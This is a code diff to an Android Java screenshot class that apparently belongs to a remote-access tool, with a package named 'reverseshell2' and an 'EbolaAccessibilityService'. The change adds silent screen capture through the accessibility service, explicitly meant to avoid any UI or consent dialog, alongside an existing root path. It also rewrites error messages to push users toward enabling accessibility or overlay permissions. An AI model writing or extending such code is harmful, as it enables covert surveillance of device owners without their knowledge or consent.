@@ -14,11 +14,13 @@ import android.os.Build;
 import android.os.Handler;
 import android.os.Looper;
 import android.os.SystemClock;
+import android.provider.Settings;
 import android.util.Base64;
 import android.util.DisplayMetrics;
 import android.util.Log;
 import android.view.WindowManager;
 
+import com.example.reverseshell2.EbolaAccessibilityService;
 import com.example.reverseshell2.ScreenshotActivity;
 
 import java.io.ByteArrayOutputStream;
@@ -30,11 +32,15 @@ import java.nio.ByteBuffer;
 /**
  * Capture d'ecran de l'appareil, compatible protocole multi-client.
  *
- * Deux methodes :
+ * Trois methodes, dans l'ordre :
  *  1. Root (silencieuse, sans UI) : "su -c screencap -p <fichier>" dans le cache
  *     prive de l'app ; le fichier est lu puis supprime immediatement.
- *  2. Repli MediaProjection (appareil non root) : lance ScreenshotActivity qui
- *     affiche le dialogue de consentement systeme, capture une image unique via
+ *  2. Service d'accessibilite (Android 11+, silencieuse, sans root ni overlay) :
+ *     AccessibilityService.takeScreenshot, actif si l'utilisateur a active le
+ *     service une seule fois dans les parametres.
+ *  3. Repli MediaProjection (appareil non root plus ancien ou service
+ *     d'accessibilite inactif) : lance ScreenshotActivity qui affiche le
+ *     dialogue de consentement systeme, capture une image unique via
  *     VirtualDisplay/ImageReader puis se ferme. Le resultat est renvoye en
  *     base64 (PNG) via callback, jamais ecrit dans le stockage partage.
  *
@@ -53,6 +59,8 @@ public class ScreenCapture {
             "com.example.reverseshell2.SCREENSHOT_ATTEMPT";
     private static final String TAG = "ScreenCapture";
     private static final long ROOT_TIMEOUT_MS = 4000L;
+    // Capture silencieuse non-root via AccessibilityService.takeScreenshot (API 30+).
+    private static final long ACCESSIBILITY_TIMEOUT_MS = 6000L;
     private static final long PROJECTION_TIMEOUT_MS = 5000L;
     // Delai laisse a ScreenshotActivity pour demarrer apres startActivity.
     private static final long ACTIVITY_START_CHECK_MS = 4000L;
@@ -152,7 +160,21 @@ public class ScreenCapture {
                     finish(attemptId, b64, null);
                     return;
                 }
-                // Repli non-root : consentement systeme via une activite transparente.
+                // Repli non-root silencieux : service d'accessibilite (Android 11+,
+                // canTakeScreenshot) -> aucune UI, aucun dialogue de consentement.
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                    try {
+                        b64 = AccessibilityScreenshot.capture(app, ACCESSIBILITY_TIMEOUT_MS);
+                    } catch (Throwable t) {
+                        Log.w(TAG, "capture accessibilite indisponible: " + t);
+                        b64 = null;
+                    }
+                    if (b64 != null && !b64.isEmpty()) {
+                        finish(attemptId, b64, null);
+                        return;
+                    }
+                }
+                // Repli non-root avec UI : consentement systeme via une activite transparente.
                 handler.post(new Runnable() {
                     @Override
                     public void run() {
@@ -184,10 +206,7 @@ public class ScreenCapture {
                                             && consentActivityStarted;
                                 }
                                 if (!started) {
-                                    finish(attemptId, null,
-                                            "dialogue de consentement impossible a afficher "
-                                                    + "(autorisez 'Afficher par-dessus les autres "
-                                                    + "applications' pour l'app puis reessayez)");
+                                    finish(attemptId, null, launchErrorMessage(app));
                                 }
                             }
                         }, ACTIVITY_START_CHECK_MS);
@@ -217,6 +236,46 @@ public class ScreenCapture {
         synchronized (LOCK) {
             return attemptId != 0L && activeAttemptId == attemptId;
         }
+    }
+
+    /**
+     * Message d'echec precis quand l'activite de consentement n'a pas demarre
+     * (Android 10+ bloque les demarrages d'activite depuis l'arriere-plan sans
+     * permission d'overlay ; Android 11+ peut eviter ce dialogue via le service
+     * d'accessibilite, actif ou non).
+     */
+    private static String launchErrorMessage(Context app) {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            boolean overlay = false;
+            try {
+                overlay = Settings.canDrawOverlays(app);
+            } catch (Throwable ignored) {
+            }
+            boolean accActive = false;
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                try {
+                    accActive = EbolaAccessibilityService.isEnabled(app);
+                } catch (Throwable ignored) {
+                }
+            }
+            if (!overlay) {
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                    if (accActive) {
+                        return "capture impossible : le service d'accessibilite n'a pas pu capturer "
+                                + "(ecran verrouille ou contenu securise) et le repli MediaProjection "
+                                + "exige 'Afficher par-dessus les autres applications'";
+                    }
+                    return "dialogue de consentement impossible a afficher (non root) : activez "
+                            + "le service d'accessibilite de l'app une seule fois pour des captures "
+                            + "silencieuses, ou autorisez 'Afficher par-dessus les autres "
+                            + "applications' pour le repli MediaProjection";
+                }
+                return "dialogue de consentement impossible a afficher "
+                        + "(autorisez 'Afficher par-dessus les autres applications' pour l'app "
+                        + "puis reessayez)";
+            }
+        }
+        return "dialogue de consentement impossible a afficher (demarrage en arriere-plan bloque)";
     }
 
     /** Termine l'essai donne s'il est encore actif ; callback appele une seule fois. */
